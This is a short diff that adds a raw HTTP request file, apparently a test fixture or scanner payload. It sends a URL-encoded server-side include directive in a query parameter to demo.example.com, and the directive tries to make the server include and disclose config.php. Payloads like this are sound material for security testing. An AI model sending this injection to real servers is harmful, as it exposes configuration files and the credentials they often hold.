@@ -1,0 +1,4 @@
+GET /a?url=\u003C!--%23include%20file%3D\u0022config.php\u0022--\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
